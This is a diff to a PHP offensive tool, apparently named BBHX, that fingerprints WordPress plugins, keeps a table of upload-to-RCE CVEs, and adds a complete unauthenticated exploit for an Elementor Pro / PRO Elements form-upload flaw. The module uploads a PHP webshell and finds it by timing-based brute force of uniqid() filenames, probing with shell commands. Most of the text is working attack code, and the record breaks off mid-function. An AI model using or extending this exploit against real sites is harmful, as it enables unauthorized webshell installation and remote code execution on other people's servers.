@@ -14,7 +14,7 @@
  */
 
 // ------------------------------------------------------------------ globals
-define('BBHX_VERSION', '2.0.0');
+define('BBHX_VERSION', '2.1.0');
 
 $G = [
     'color' => true,
@@ -144,16 +144,18 @@ class Http {
             curl_setopt($ch, CURLOPT_POST, true);
             curl_setopt($ch, CURLOPT_POSTFIELDS, $files);
         }
-        $resp = curl_exec($ch);
+        $t0     = microtime(true);
+        $resp   = curl_exec($ch);
+        $t1     = microtime(true);
         $code   = (int) curl_getinfo($ch, CURLINFO_RESPONSE_CODE);
         $effUrl = (string) curl_getinfo($ch, CURLINFO_EFFECTIVE_URL);
         $err    = curl_error($ch);
         curl_close($ch);
         if ($resp === false) {
             dbg("curl error: $err ($url)");
-            return ['code' => 0, 'body' => '', 'headers' => $hdrs, 'url' => $effUrl ?: $url, 'error' => $err];
+            return ['code' => 0, 'body' => '', 'headers' => $hdrs, 'url' => $effUrl ?: $url, 'error' => $err, 't0' => $t0, 't1' => $t1, 'time' => $t1 - $t0];
         }
-        return ['code' => $code, 'body' => $resp, 'headers' => $hdrs, 'url' => $effUrl ?: $url, 'error' => null];
+        return ['code' => $code, 'body' => $resp, 'headers' => $hdrs, 'url' => $effUrl ?: $url, 'error' => null, 't0' => $t0, 't1' => $t1, 'time' => $t1 - $t0];
     }
 }
 
@@ -194,19 +196,35 @@ function detect_wordpress(Http $h) {
 function probe_plugin_slugs() {
     return [
         'wp-file-manager', 'simple-file-list', 'theme-file-manager', 'file-manager',
-        'revslider', 'woocommerce', 'elementor', 'contact-form-7', 'wordpress-seo',
+        'revslider', 'woocommerce', 'elementor', 'elementor-pro', 'pro-elements',
+        'contact-form-7', 'wordpress-seo',
         'wp-symposium', 'akismet', 'hello-dolly', 'classic-editor',
         'wp-fastest-cache', 'litespeed-cache', 'wordfence', 'updraftplus', 'jetpack',
     ];
 }
 
-/** file penanda utama per plugin (dipakai kalau readme.txt dihapus/diblok) */
+/** file statis (non-.php) penanda plugin: kalau non-404 = plugin terpasang */
+function probe_plugin_statics($slug) {
+    $map = [
+        'wp-file-manager'  => ['readme.txt'],
+        'simple-file-list' => ['readme.txt'],
+        'revslider'        => ['release_log.txt', 'readme.txt'],   // premium: release_log.txt
+        'wp-symposium'     => ['readme.txt'],
+        'pro-elements'     => ['changelog.txt', 'license.txt', 'readme.txt'], // readme.txt 0 byte, changelog ada
+        'elementor-pro'    => ['readme.txt', 'changelog.txt', 'license.txt'],
+    ];
+    return $map[$slug] ?? [];
+}
+
+/** file utama plugin (.php) — non-404 = plugin terpasang (kalau server nge-serve/eksekusi file .php) */
 function probe_plugin_files($slug) {
     $map = [
         'wp-file-manager'    => ['file_folder_manager.php', 'lib/php/connector.minimal.php'],
         'simple-file-list'   => ['ee-simple-file-list.php', 'ee-upload-engine.php'],
         'revslider'          => ['revslider.php'],
         'wp-symposium'       => ['wp-symposium.php', 'server/php/index.php'],
+        'pro-elements'       => ['pro-elements.php'],   // PRO Elements: readme.txt kosong, versi dari header file utama
+        'elementor-pro'      => ['elementor-pro.php'],  // Elementor Pro
     ];
     return $map[$slug] ?? [];
 }
@@ -230,28 +248,40 @@ function enum_plugins(Http $h, $homeBody) {
             $readme = true;
             if (preg_match('/^\s*Stable tag:\s*([0-9][^\r\n]*)/mi', $r['body'], $mm)) $version = trim($mm[1]);
         }
-        if (!$readme && $version === null && $s === 'revslider') {
+        if ($version === null && $s === 'revslider') {
             // revslider premium: gak ada readme.txt; versi ada di release_log.txt
             $rl = $h->request($h->u('/wp-content/plugins/revslider/release_log.txt'));
             if ($rl['code'] === 200 && preg_match('/^\s*version\s+([0-9][0-9.]*)/mi', $rl['body'], $mm)) $version = $mm[1];
         }
-        if (!$readme && !isset($pageSlugs[$s])) {
-            // readme.txt 404/diblok -> cek file utama plugin (non-404 = plugin terpasang)
-            foreach (probe_plugin_files($s) as $rel) {
+        // 1) file statis (readme/changelog/license/release_log) -> non-404 = plugin terpasang
+        foreach (probe_plugin_statics($s) as $rel) {
+            if ($rel === 'readme.txt' && $readme) continue; // udah dicek di atas
+            $st = $h->request($h->u("/wp-content/plugins/$s/$rel"));
+            if ($st['code'] !== 404) { $fileFound = true; break; }
+        }
+        // 2) file utama .php: dihitung TERPASANG hanya kalau code 200 (server nge-serve / nge-eksekusi .php).
+        //    403/401 (mis. nginx deny rule utk .php di wp-content) = tidak conclusif -> jangan dipakai sbg bukti.
+        $markers = probe_plugin_files($s);
+        if ($markers && $version === null) {
+            foreach ($markers as $rel) {
                 $f = $h->request($h->u("/wp-content/plugins/$s/$rel"));
-                if ($f['code'] !== 404) { $fileFound = true; break; }
+                if ($f['code'] !== 200) continue;
+                $fileFound = true;
+                if ($version === null && preg_match('/^\s*\*?\s*Version:\s*([0-9][0-9.]*)/mi', $f['body'], $mm)) $version = $mm[1];
+                break;
             }
         }
-        if ($fileFound && $version === null && $s === 'revslider') {
-            // fallback: header plugin di revslider.php ("Version: 3.0.95")
-            $mf = $h->request($h->u('/wp-content/plugins/revslider/revslider.php'));
-            if ($mf['code'] === 200 && preg_match('/^\s*\*?\s*Version:\s*([0-9][0-9.]*)/mi', $mf['body'], $mm)) $version = $mm[1];
+        if ($version === null) {
+            // changelog.txt: versi = heading pertama ("= 4.4.4 - 2026-12-21 =" gaya Elementor,
+            // "#### 4.1.0 - 2026-05-26" gaya PRO Elements). readme.txt pro-elements ukurannya 0 byte.
+            $cl = $h->request($h->u("/wp-content/plugins/$s/changelog.txt"));
+            if ($cl['code'] === 200 && preg_match('/(?:^|\n)\s*(?:=+|#{1,6})?\s*([0-9][0-9.]*)\s+-\s*\d{4}/', substr($cl['body'], 0, 6000), $mm)) $version = $mm[1];
         }
         if ($readme || $fileFound || isset($pageSlugs[$s])) {
             $plugins[$s] = [
                 'version' => $version,
                 'readme'  => $readme,
-                'source'  => isset($pageSlugs[$s]) ? 'page' : ($readme ? 'probe' : 'file'),
+                'source'  => isset($pageSlugs[$s]) ? 'page' : ($fileFound ? 'file' : 'probe'),
             ];
         }
     }
@@ -272,7 +302,8 @@ function wfm_check(Http $h, array $plugins = []) {
     if (!$res['plugin']) {
         $r = $h->request($h->u('/wp-content/plugins/wp-file-manager/file_folder_manager.php'));
         $res['main_code'] = $r['code'];
-        if ($r['code'] !== 404) { $res['plugin'] = true; $res['source'] = 'file'; }
+        // sama kayak enum_plugins: 403 (mis. nginx deny .php) bukan bukti plugin ada; cuma 200 yang dihitung
+        if ($r['code'] === 200) { $res['plugin'] = true; $res['source'] = 'file'; }
     }
     $c = $h->request($h->u('/wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php'));
     $res['connector_code'] = $c['code'];
@@ -286,7 +317,7 @@ function wfm_check(Http $h, array $plugins = []) {
 function print_wfm($wfm) {
     head('WP-FILE-MANAGER');
     if (empty($wfm['plugin'])) {
-        dim('plugin wp-file-manager: TIDAK terdeteksi (readme.txt & file utama 404)');
+        dim('plugin wp-file-manager: TIDAK terdeteksi (readme.txt & file utama gak ada / diblok: main=' . ($wfm['main_code'] ?? '?') . ')');
         return;
     }
     $ver = !empty($wfm['version']) ? ' versi ' . $wfm['version'] : ' (versi tidak diketahui)';
@@ -392,6 +423,8 @@ function vuln_db() {
             ['slug' => 'simple-file-list', 'max' => '4.2.2',  'title' => 'Upload .png lalu rename ke .php (unauth)',              'cve' => 'CVE-2020-36847', 'type' => 'Upload -> RCE'],
             ['slug' => 'revslider',        'max' => '3.0.95', 'title' => 'AJAX update_plugin zip upload (unauth)',                'cve' => 'CVE-2014-9735',  'type' => 'Upload -> RCE'],
             ['slug' => 'wp-symposium',     'max' => '14.11',  'title' => 'UploadHandler arbitrary file upload (unauth)',          'cve' => 'CVE-2014-10021', 'type' => 'Upload -> RCE'],
+            ['slug' => 'pro-elements',     'max' => '4.2.1',  'title' => 'Elementor Form File Upload: file kosong di index 0 bikin validasi return -> upload .php unauth', 'cve' => 'CVE-2026-32475', 'type' => 'Upload -> RCE'],
+            ['slug' => 'elementor-pro',    'max' => '4.2.1',  'title' => 'Elementor Pro Form File Upload: file kosong di index 0 bikin validasi return -> upload .php unauth', 'cve' => 'CVE-2026-32475', 'type' => 'Upload -> RCE'],
         ],
     ];
 }
@@ -807,6 +840,471 @@ function try_revslider(Http $h, $shellName) {
     return $h->u('/wp-content/plugins/revslider/temp/update_extract/revslider/' . $shellName);
 }
 
+// ------------------------------------------------------------------ strategi unauth: Elementor Pro / PRO Elements (CVE-2026-32475)
+// Form widget Elementor (Elementor Pro / PRO Elements <= 4.2.1), field File Upload non-required.
+// Upload multipart dgn 2 file utk field yg sama:
+//   index 0 = file kosong (filename="")  -> UPLOAD_ERR_NO_FILE
+//   index 1 = payload .php
+// Bug di modules/forms/fields/upload.php validation():
+//   if (!$required && UPLOAD_ERR_NO_FILE === err) return;   <- harusnya continue
+//   -> file index 1 belum divalidasi tapi validation() langsung selesai; process_field() skip yg
+//      error lalu move yg payload ke wp-content/uploads/elementor/forms/<uniqid>.php.
+// Nama file = uniqid().'.'.ext (tidak bisa dikontrol) -> dicari via timing brute-force:
+//   uniqid() = sprintf('%08x%05x', sec, usec) dan selalu terjadi SEBELUM response diterima.
+
+/** ambil nilai atribut HTML (name="..." / name='...' / name=nilai) */
+function pe_attr($tag, $name, $default = null) {
+    if (!preg_match('/(?:\s|^)' . preg_quote($name, '/') . '\s*=\s*(?:"([^"]*)"|\'([^\']*)\'|([^\s"\'>]+))/i', $tag, $m)) return $default;
+    $v = '';
+    foreach ([1, 2, 3] as $i) {
+        if (isset($m[$i]) && $m[$i] !== '') { $v = $m[$i]; break; }
+    }
+    return html_entity_decode($v, ENT_QUOTES, 'UTF-8');
+}
+
+/** atribut boolean (mis. required / checked / selected / multiple) */
+function pe_has_attr($tag, $name) {
+    return (bool) preg_match('/(?:\s|^)' . preg_quote($name, '/') . '(?=[\s=\/>])/i', $tag);
+}
+
+/** nilai dummy yg masuk akal utk field non-file (biar validasi required field lain lolos) */
+function pe_dummy_value($type, $name, $current = '') {
+    if ($current !== '') return $current;
+    $n = strtolower($name);
+    if ($type === 'email' || strpos($n, 'email') !== false || strpos($n, 'mail') !== false) return 'bbhx@example.com';
+    if ($type === 'url' || strpos($n, 'url') !== false || strpos($n, 'website') !== false || strpos($n, 'situs') !== false) return 'https://example.com';
+    if ($type === 'number') return '1';
+    if ($type === 'tel' || strpos($n, 'phone') !== false || strpos($n, 'telp') !== false || strpos($n, 'whatsapp') !== false) return '081234567890';
+    if ($type === 'time') return '12:00';
+    if ($type === 'date') return date('Y-m-d');
+    if ($type === 'password') return 'Bbhx#2026!';
+    return 'bbhx';
+}
+
+/** kandidat form Elementor (post_id, form_id, field upload, isian field lain) dari HTML satu halaman */
+function pe_parse_forms($html, $pageUrl) {
+    $out = [];
+    if (!preg_match_all('/<form\b([^>]*)>(.*?)<\/form>/is', $html, $fm, PREG_SET_ORDER)) return $out;
+
+    // nilai <select>: opsi selected / opsi pertama
+    $selectVals = [];
+    if (preg_match_all('/<select\b([^>]*)>(.*?)<\/select>/is', $html, $sm, PREG_SET_ORDER)) {
+        foreach ($sm as $s) {
+            $name = pe_attr('<select ' . $s[1] . '>', 'name');
+            if ($name === null || $name === '') continue;
+            $val = ''; $first = '';
+            if (preg_match_all('/<option\b[^>]*>/i', $s[2], $om)) {
+                foreach ($om[0] as $otag) {
+                    $v = (string) pe_attr($otag, 'value', '');
+                    if ($first === '' && $v !== '') $first = $v;
+                    if (pe_has_attr($otag, 'selected')) { $val = $v; break; }
+                }
+            }
+            $selectVals[$name] = $val !== '' ? $val : $first;
+        }
+    }
+
+    foreach ($fm as $f) {
+        if (!preg_match('/(?:\s|^)class\s*=\s*["\'][^"\']*\belementor-form\b/i', $f[1])) continue;
+        $inner = $f[2];
+        $meta = []; $fields = []; $uploads = [];
+        if (preg_match_all('/<(input|textarea|select)\b[^>]*>/i', $inner, $tm, PREG_SET_ORDER)) {
+            foreach ($tm as $t) {
+                $tag = $t[0]; $kind = strtolower($t[1]);
+                $name = pe_attr($tag, 'name');
+                if ($name === null || $name === '') continue;
+                if (in_array($name, ['post_id', 'form_id', 'queried_id'], true)) { $meta[$name] = (string) pe_attr($tag, 'value', ''); continue; }
+                if (!preg_match('/^form_fields\[([^\]]+)\]/', $name, $nm)) continue;
+                $id = $nm[1];
+                if ($kind === 'input') {
+                    $type = strtolower((string) pe_attr($tag, 'type', 'text'));
+                    if ($type === 'file') {
+                        $uploads[] = ['field' => $id, 'required' => pe_has_attr($tag, 'required')];
+                        continue;
+                    }
+                    if (in_array($type, ['submit', 'button', 'image', 'reset'], true)) continue;
+                    if (preg_match('/display\s*:\s*none/i', (string) pe_attr($tag, 'style', ''))) continue; // honeypot: jangan diisi
+                    if ($type === 'hidden') { if (!isset($fields[$name])) $fields[$name] = (string) pe_attr($tag, 'value', ''); continue; }
+                    if ($type === 'radio' || $type === 'checkbox') {
+                        $v = (string) pe_attr($tag, 'value', '1');
+                        if (!isset($fields[$name]) || pe_has_attr($tag, 'checked')) $fields[$name] = $v !== '' ? $v : '1';
+                        continue;
+                    }
+                    $val = (string) pe_attr($tag, 'value', '');
+                    if (pe_has_attr($tag, 'required') || $val !== '') {
+                        if (!isset($fields[$name]) || $fields[$name] === '') $fields[$name] = pe_dummy_value($type, $name, $val);
+                    }
+                } elseif ($kind === 'textarea') {
+                    if (pe_has_attr($tag, 'required') && !isset($fields[$name])) $fields[$name] = 'bbhx';
+                } elseif (!isset($fields[$name]) && isset($selectVals[$name])) {
+                    $fields[$name] = $selectVals[$name];
+                }
+            }
+        }
+        if (!$uploads) continue;
+        $formId = $meta['form_id'] ?? ''; $postId = $meta['post_id'] ?? '';
+        $pick = null;
+        foreach ($uploads as $u) { if (empty($u['required'])) { $pick = $u; break; } }
+        $post = [
+            'action'     => 'elementor_pro_forms_send_form',
+            'post_id'    => $postId,
+            'form_id'    => $formId,
+            'queried_id' => ($meta['queried_id'] ?? '') !== '' ? $meta['queried_id'] : $postId,
+            'referrer'   => $pageUrl,
+        ] + $fields;
+        $out[] = [
+            'page' => $pageUrl, 'post_id' => $postId, 'form_id' => $formId,
+            'field' => $pick['field'] ?? $uploads[0]['field'],
+            'upload_required' => $pick === null,
+            'post' => $post,
+        ];
+    }
+    return $out;
+}
+
+/** fetch halaman sekali aja per URL (dipakai discovery form; bisa dipanggil beberapa modul) */
+function pe_fetch_page(Http $h, $url) {
+    static $cache = [];
+    $key = (string) $url;
+    if (!array_key_exists($key, $cache)) $cache[$key] = $h->request($key);
+    return $cache[$key];
+}
+
+/** daftar URL halaman yg mungkin memuat form Elementor (home, REST pages/posts, link homepage, sitemap) */
+function pe_page_urls(Http $h, $max = 40) {
+    $urls = [];
+    $add = function ($u) use (&$urls, $h, $max) {
+        if (count($urls) >= $max) return;
+        $u = html_entity_decode(trim((string) $u), ENT_QUOTES, 'UTF-8');
+        if ($u === '') return;
+        if (starts_with($u, '/')) $u = $h->abs($u);
+        if (!preg_match('#^https?://#i', $u)) return;
+        $hp = parse_url($h->base); $up = parse_url($u);
+        if (strcasecmp($hp['host'] ?? '', $up['host'] ?? '') !== 0) return;
+        if (preg_match('#/(wp-admin|wp-content|wp-includes|wp-json|wp-login\.php|xmlrpc\.php|feed)(/|$|\?)#i', $u)) return;
+        $urls[$u] = true;
+    };
+    $add($h->base . '/');
+    foreach (['pages' => 30, 'posts' => 10] as $type => $n) {
+        foreach (['/?rest_route=/wp/v2/' . $type, '/wp-json/wp/v2/' . $type] as $ep) {
+            $sep = has($ep, '?') ? '&' : '?';
+            $r = $h->request($h->u($ep . $sep . 'per_page=' . $n . '&_fields=id,link'));
+            if ($r['code'] !== 200) continue;
+            $j = json_decode($r['body'], true);
+            if (!is_array($j)) continue;
+            foreach ($j as $p) { if (!empty($p['link'])) $add($p['link']); }
+            break; // endpoint ini jalan
+        }
+    }
+    if (count($urls) <= 1) {
+        // REST mati/diblok -> fallback: link internal di homepage + sitemap
+        $home = pe_fetch_page($h, $h->base . '/');
+        if (preg_match_all('/href=["\']([^"\']+)["\']/i', $home['body'], $m)) {
+            foreach ($m[1] as $u) $add($u);
+        }
+        foreach (['/wp-sitemap.xml', '/sitemap.xml', '/sitemap_index.xml'] as $sm) {
+            $r = $h->request($h->u($sm));
+            if ($r['code'] === 200 && has($r['body'], '<loc>')) {
+                if (preg_match_all('#<loc>\s*([^<\s]+)\s*</loc>#i', $r['body'], $m)) {
+                    foreach ($m[1] as $u) $add($u);
+                }
+                break;
+            }
+        }
+    }
+    return array_keys($urls);
+}
+
+/** kirim submit form Elementor; $files = ['form_fields[file][1]' => CURLFile|CURLStringFile, ...] */
+function pe_send(Http $h, array $cand, array $files) {
+    $fields = $cand['post'];
+    foreach ($files as $k => $v) $fields[$k] = $v;
+    $r = $h->request($h->u('/wp-admin/admin-ajax.php'), null, $fields);
+    $j = json_decode((string) $r['body'], true);
+    $res = ['ok' => false, 'errors' => [], 'message' => '', 't0' => $r['t0'], 't1' => $r['t1'], 'code' => $r['code']];
+    if (is_array($j)) {
+        $d = $j['data'] ?? [];
+        $res['ok'] = !empty($j['success']);
+        $errs = is_array($d['errors'] ?? null) ? $d['errors'] : [];
+        // Elementor ngirim noise {"":""} tiap validasi gagal (add_error(null) di ajax_send_form) -> buang
+        foreach ($errs as $ek => $ev) if ((string) $ek === '' && (string) $ev === '') unset($errs[$ek]);
+        $res['errors'] = $errs;
+        $res['message'] = (string) ($d['message'] ?? '');
+    } else {
+        $res['message'] = 'respons bukan JSON (code ' . $r['code'] . '): ' . substr(strip_tags((string) $r['body']), 0, 100);
+    }
+    return $res;
+}
+
+/** microsecond epoch -> 13 hex ala uniqid(): sprintf('%08x%05x', sec, usec) */
+function pe_us_hex($us) {
+    $us = (int) $us;
+    return sprintf('%08x%05x', intdiv($us, 1000000), $us % 1000000);
+}
+
+/** kebalikan pe_us_hex: '6b336b9054fd9' -> microsecond epoch (null kalau bukan 13 hex) */
+function pe_hex_us($hex) {
+    if (!preg_match('/^[0-9a-f]{13}$/i', (string) $hex)) return null;
+    return hexdec(substr($hex, 0, 8)) * 1000000 + hexdec(substr($hex, 8, 5));
+}
+
+/**
+ * Probe kandidat nama file <uniqid>.<ext> paralel (curl_multi). $next(): microsecond epoch berikutnya / null.
+ * Hit kalau body memuat 'BBHX_OK' (shell tereksekusi) atau penanda source shell (file ada tapi tidak dieksekusi).
+ */
+function pe_probe_seq(Http $h, $base, $ext, $conc, $limit, $deadline, callable $next) {
+    $mh = curl_multi_init();
+    $active = []; $probed = 0; $done = 0; $codes = []; $hit = null; $exec = false;
+    $query = '?bbhx=' . rawurlencode('echo BBHX_OK');
+    $mk = function ($us) use ($h, $base, $ext, $query) {
+        $ch = curl_init(rtrim($base, '/') . '/' . pe_us_hex($us) . '.' . $ext . $query);
+        curl_setopt_array($ch, [
+            CURLOPT_RETURNTRANSFER => true,
+            CURLOPT_TIMEOUT        => 10,
+            CURLOPT_CONNECTTIMEOUT => 5,
+            CURLOPT_FOLLOWLOCATION => false,
+            CURLOPT_USERAGENT      => $h->ua,
+            CURLOPT_ENCODING       => '',
+            CURLOPT_SSL_VERIFYPEER => false,
+            CURLOPT_SSL_VERIFYHOST => 0,
+        ]);
+        return $ch;
+    };
+    $fill = function () use (&$active, &$probed, $mh, $conc, $limit, $deadline, $next, $mk) {
+        while (count($active) < $conc && $probed < $limit) {
+            if (microtime(true) > $deadline) return;
+            $us = $next();
+            if ($us === null) return;
+            $ch = $mk($us);
+            curl_multi_add_handle($mh, $ch);
+            $active[spl_object_id($ch)] = $ch;
+            $probed++;
+        }
+    };
+    $start = microtime(true); $lastLog = $start;
+    $fill();
+    do {
+        curl_multi_exec($mh, $running);
+        while ($info = curl_multi_info_read($mh)) {
+            $ch = $info['handle']; $id = spl_object_id($ch);
+            unset($active[$id]);
+            $done++;
+            if ($info['result'] === CURLE_OK) {
+                $code = (int) curl_getinfo($ch, CURLINFO_RESPONSE_CODE);
+                $body = (string) curl_multi_getcontent($ch);
+                $codes[$code] = ($codes[$code] ?? 0) + 1;
+                if ($code === 200 && $hit === null) {
+                    if (has($body, 'BBHX_OK')) {
+                        $hit = preg_replace('/\?.*$/', '', (string) curl_getinfo($ch, CURLINFO_EFFECTIVE_URL));
+                        $exec = true;
+                    } elseif (has($body, 'bbhx webshell') || has($body, 'semua exec function disabled')) {
+                        $hit = preg_replace('/\?.*$/', '', (string) curl_getinfo($ch, CURLINFO_EFFECTIVE_URL));
+                    }
+                }
+            }
+            curl_multi_remove_handle($mh, $ch);
+        }
+        if ($hit !== null || microtime(true) > $deadline) break;
+        $fill();
+        if ($active && curl_multi_select($mh, 0.05) === -1) usleep(1000);
+        $now = microtime(true);
+        if ($hit === null && $now - $lastLog >= 4.0) {
+            $lastLog = $now;
+            dim(sprintf('probe timing %d/%d (%.0f req/s, %.0f dtk)', $done, $limit, $done / max(0.001, $now - $start), $now - $start));
+        }
+    } while ($active || $done < $probed);
+    foreach ($active as $ch) curl_multi_remove_handle($mh, $ch);
+    curl_multi_close($mh);
+    return ['hit' => $hit, 'exec' => $exec, 'probed' => $done, 'codes' => $codes, 'secs' => microtime(true) - $start];
+}
+
+/**
+ * Cari file <uniqid>.<ext> hasil upload.
+ * Fase 1 (utama): uniqid() selalu terjadi SEBELUM response diterima -> scan MUNDUR dari T1 - 1ms.
+ *   Biaya probe = (sisa kerja server setelah uniqid + perjalanan balik network) - 1ms.
+ *   Di lab: sisa kerja ~8.7ms -> ~8.700 probe (~8 dtk pada ~1.100 req/s).
+ * Fase 2 (cadangan): melebar dari estimasi kalibrasi (T0 exploit + durasi request kalibrasi),
+ *   berguna kalau form punya action lambat setelah upload (mis. email SMTP) shg T1 jauh di belakang uniqid().
+ */
+function pe_timing_search(Http $h, $base, $ext, $t1, $calUs, array $opts) {
+    $max = max(1000, (int) ($opts['pe_max'] ?? 150000));
+    $conc = max(1, min(100, (int) ($opts['pe_conc'] ?? 40)));
+    $deadline = microtime(true) + max(5, (int) ($opts['pe_time'] ?? 180));
+
+    $budget1 = (int) ceil($max * 0.65);
+    $hi1 = (int) floor(((float) $t1 - 0.001) * 1000000);
+    $lo1 = $hi1 - $budget1 + 1;
+    $cur = $hi1;
+    $r = pe_probe_seq($h, $base, $ext, $conc, $budget1, $deadline, function () use (&$cur, $lo1) {
+        return $cur >= $lo1 ? $cur-- : null;
+    });
+    if ($r['hit'] !== null) return $r;
+
+    $left = $max - $r['probed'];
+    if ($left > 0 && $calUs > 0 && microtime(true) < $deadline) {
+        $k = 0; $cap = $left * 4 + 16;
+        $r2 = pe_probe_seq($h, $base, $ext, $conc, $left, $deadline, function () use (&$k, $cap, $calUs, $lo1, $hi1) {
+            while ($k < $cap) {
+                $off = ($k % 2 === 1) ? -intdiv($k + 1, 2) : intdiv($k, 2); // 0, -1, +1, -2, +2, ...
+                $k++;
+                $us = $calUs + $off;
+                if ($us >= $lo1 && $us <= $hi1) continue; // sudah diprobe di fase 1
+                return $us;
+            }
+            return null;
+        });
+        $r2['probed'] += $r['probed'];
+        $r2['codes'] = $r['codes'] + $r2['codes'];
+        return $r2;
+    }
+    return $r;
+}
+
+/** file sudah terupload oleh request $sent -> cari namanya via timing, lalu cek eksekusi */
+function pe_finish_upload(Http $h, array $sent, $calibDur, $ext, array $opts) {
+    $t0 = (float) $sent['t0']; $t1 = (float) $sent['t1'];
+    $base = $h->u('/wp-content/uploads/elementor/forms/');
+    $calUs = $calibDur > 0 ? (int) round(($t0 + (float) $calibDur) * 1000000) : 0;
+    info(sprintf('upload sukses (request %.0f ms) -> cari nama file <uniqid>.%s via timing...', ($t1 - $t0) * 1000, $ext));
+    $res = pe_timing_search($h, $base, $ext, $t1, $calUs, $opts);
+    $rate = $res['probed'] / max(0.001, $res['secs']);
+    if ($res['hit'] === null) {
+        $codes = [];
+        foreach ($res['codes'] as $c => $n) $codes[] = "HTTP $c x$n";
+        warn(sprintf('nama file tidak ketemu setelah %d probe (%.1f dtk, %.0f req/s; %s)', $res['probed'], $res['secs'], $rate, implode(', ', $codes) ?: 'tidak ada respons'));
+        dim('coba naikkan --pe-max / --pe-time, atau turunkan --pe-conc kalau target lambat');
+        return ['status' => 'notfound', 'probed' => $res['probed']];
+    }
+    $url = $res['hit'];
+    record('pe_upload', [
+        'ext'    => $ext,
+        'status' => !empty($res['exec']) ? 'shell' : 'found-noexec',
+        'url'    => $url,
+        'probes' => $res['probed'],
+        'secs'   => round($res['secs'], 1),
+    ]);
+    if (!empty($res['exec'])) {
+        ok(sprintf('file ketemu & tereksekusi: %s (%d probe, %.1f dtk, %.0f req/s)', $url, $res['probed'], $res['secs'], $rate));
+        return ['status' => 'shell', 'url' => $url, 'probed' => $res['probed']];
+    }
+    warn(sprintf('file ketemu TAPI tidak dieksekusi sebagai PHP: %s (%d probe, %.1f dtk)', $url, $res['probed'], $res['secs']));
+    dim('server membalas isi/source file, bukan hasil eksekusi (ekstensi tidak dipetakan ke PHP handler?)');
+    return ['status' => 'found_noexec', 'url' => $url, 'probed' => $res['probed']];
+}
+
+/**
+ * Modul unauth PRO Elements / Elementor Pro (CVE-2026-32475).
+ * $knownPatched = true kalau versi terdeteksi > 4.2.1 (langsung arahkan ke kredensial, kecuali --pe-alt).
+ */
+function try_proelements(Http $h, $shellName, array $opts, $knownPatched = false) {
+    if (!class_exists('CURLStringFile')) { warn('pro-elements: butuh PHP 8.1+ (CURLStringFile tidak tersedia)'); return null; }
+    $ext = strtolower((string) pathinfo($shellName, PATHINFO_EXTENSION));
+    if ($ext === '') { $shellName .= '.php'; $ext = 'php'; }
+    $baseName = pathinfo($shellName, PATHINFO_FILENAME) ?: 'bbhx';
+    $payload = local_shell_file();
+    $mime = 'application/x-php';
+
+    $alt = false;
+    if ($knownPatched) {
+        warn('plugin terdeteksi versi > 4.2.1 -> sudah ditambal utk CVE-2026-32475 (unauth upload via form)');
+        if (empty($opts['pe_alt'])) {
+            dim('jalur unauth form dilewati; pakai kredensial (-U/-P) utk pasang shell (atau --pe-alt utk coba ekstensi alternatif)');
+            return null;
+        }
+        $alt = true;
+        info('--pe-alt aktif: coba upload biasa dgn ekstensi PHP alternatif (php8/php9/php10) yg mungkin diizinkan file_types admin...');
+    }
+
+    $pages = pe_page_urls($h);
+    dbg('pro-elements: ' . count($pages) . ' halaman kandidat');
+    $seen = []; $tried = 0; $reason = ''; $sawForm = false; $sawRequired = false;
+    foreach ($pages as $pu) {
+        $r = pe_fetch_page($h, $pu);
+        if ($r['code'] !== 200) continue;
+        foreach (pe_parse_forms($r['body'], $pu) as $c) {
+            if ($c['post_id'] === '' || $c['form_id'] === '') continue;
+            $key = $c['form_id'] . '|' . $c['field'];
+            if (isset($seen[$key])) continue;
+            $seen[$key] = true; $sawForm = true;
+            $f = $c['field'];
+            if ($tried >= 8) break 2;
+            if (!$alt) {
+                if (!empty($c['upload_required'])) { $sawRequired = true; $reason = 'field upload di form ' . $c['form_id'] . ' wajib diisi (required)'; continue; }
+                $tried++;
+                info('coba form Elementor: post_id=' . $c['post_id'] . ' form_id=' . $c['form_id'] . ' field=' . $f . ' @ ' . $pu);
+                // 1) kalibrasi: payload doang (tanpa file kosong). Utk .php harusnya ditolak "not allowed".
+                $cal = pe_send($h, $c, ['form_fields[' . $f . '][1]' => new CURLFile($payload, $mime, $shellName)]);
+                $calDur = (float) $cal['t1'] - (float) $cal['t0'];
+                $res = null;
+                if ($cal['ok']) {
+                    // .php ternyata diizinkan file_types -> request kalibrasi ini sendiri yg mengupload
+                    $res = pe_finish_upload($h, $cal, $calDur, $ext, $opts);
+                } else {
+                    $errs = $cal['errors']; $ferr = (string) ($errs[$f] ?? ''); unset($errs[$f]);
+                    if ($errs) {
+                        $reason = 'field lain error: ' . json_encode($errs, JSON_UNESCAPED_UNICODE);
+                    } elseif (stripos($ferr, 'not allowed') === false) {
+                        $reason = 'kalibrasi ditolak: ' . substr($ferr !== '' ? $ferr : $cal['message'], 0, 140);
+                    } else {
+                        // 2) exploit: [0] = file kosong (filename=""), [1] = payload
+                        $e = pe_send($h, $c, [
+                            'form_fields[' . $f . '][0]' => new CURLStringFile('', '', 'application/octet-stream'),
+                            'form_fields[' . $f . '][1]' => new CURLFile($payload, $mime, $shellName),
+                        ]);
+                        if ($e['ok']) {
+                            $res = pe_finish_upload($h, $e, $calDur, $ext, $opts);
+                        } else {
+                            $errs = $e['errors']; $ferr = (string) ($errs[$f] ?? ''); unset($errs[$f]);
+                            if ($errs) {
+                                $reason = 'exploit: field lain error: ' . json_encode($errs, JSON_UNESCAPED_UNICODE);
+                            } elseif (stripos($ferr, 'not allowed') !== false) {
+                                $reason = 'exploit ditolak "This file type is not allowed." -> perilaku versi patched (return sudah jadi continue)';
+                                if (!empty($opts['pe_alt'])) { info('coba varian ekstensi alternatif (--pe-alt)...'); $alt = true; }
+                            } elseif (stripos($ferr, 'No file was uploaded') !== false) {
+                                $sawRequired = true; $reason = 'field upload wajib diisi (required) -> bypass gagal';
+                            } else {
+                                $reason = 'exploit gagal: ' . substr($ferr !== '' ? $ferr : $e['message'], 0, 140);
+                            }
+                        }
+                    }
+                }
+                if ($res !== null) return $res['status'] === 'shell' ? $res['url'] : null;
+                dim('form ' . $c['form_id'] . ' belum berhasil: ' . $reason);
+                continue;
+            }
+
+            // ---- mode alt (versi patched): upload biasa; cuma lolos kalau file_types field memuat ekstensi PHP non-blacklist
+            $tried++;
+            info('coba form Elementor (alt ext): post_id=' . $c['post_id'] . ' form_id=' . $c['form_id'] . ' field=' . $f . ' @ ' . $pu);
+            $cal = pe_send($h, $c, ['form_fields[' . $f . ']' => new CURLFile($payload, 'application/octet-stream', $baseName . '.bbhxz')]);
